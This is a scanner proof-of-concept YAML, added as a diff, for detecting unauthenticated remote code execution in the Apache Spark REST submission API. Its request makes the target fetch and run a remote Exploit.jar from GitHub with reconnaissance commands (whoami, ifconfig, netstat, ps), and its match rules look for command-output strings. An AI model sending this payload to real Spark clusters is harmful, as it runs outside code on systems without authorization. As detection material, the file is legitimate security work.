@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2750
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /v1/submissions/create
+    Headers: 'Content-Type: application/json'
+    PostData: |-
+      {
+      "action": "CreateSubmissionRequest",
+      "clientSparkVersion": "2.3.1",
+      "appArgs": [
+      "whoami,w,cat /proc/version,ifconfig,route,df -h,free -m,netstat -nltp,ps auxf"
+      ],
+      "appResource": "https://github.com/aRe00t/rce-over-spark/raw/master/Exploit.jar",
+      "environmentVariables": {
+      "SPARK_ENV_LOADED": "1"
+      },
+      "mainClass": "Exploit",
+      "sparkProperties": {
+      "spark.jars": "https://github.com/aRe00t/rce-over-spark/raw/master/Exploit.jar",
+      "spark.driver.supervise": "false",
+      "spark.app.name": "Exploit",
+      "spark.eventLog.enabled": "true",
+      "spark.submit.deployMode": "cluster",
+      "spark.master": "spark://your-ip:6066"
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入回显命令输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: "uid=\ngid=\nnt authority\\\nnt authority\\system\nnt-authority\nWindows IP Configuration\nEthernet adapter\nPPP adapter\nroot:x:0:0\nLinux version\ntotal \nDirectory of"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+  - auth-bypass
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Spark create 未授权访问漏洞
+    Description: |-
+      Apache Spark 是一款集群计算系统，其支持用户向管理节点提交应用，并分发给集群执行。如果管理节点未启动 ACL（访问控制），我们将可以在集群中执行任意代码。 参考链接： + https://weibo.com/ttarticle/p/show?id=2309404187794313453016 + https://xz.aliyun.com/t/2490
+      命令注入回显命令输出，响应命中任一命令输出特征（uid=/nt authority/ipconfig 等）即判定。
+      命令被禁用、输出被吞或接口需鉴权时漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: plain app="APACHE-Spark-Jobs"
+  en:
+    Name: Apache Remote Command Execution (Echo)
+    Description: |-
+      Command injection echoing command output; any command-output signature (uid=/nt authority/ipconfig etc.) confirms it.
+      Misses when command execution is disabled or output is swallowed; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Apache
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/99742b6ce6ad58b8db716da07f54fe37
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
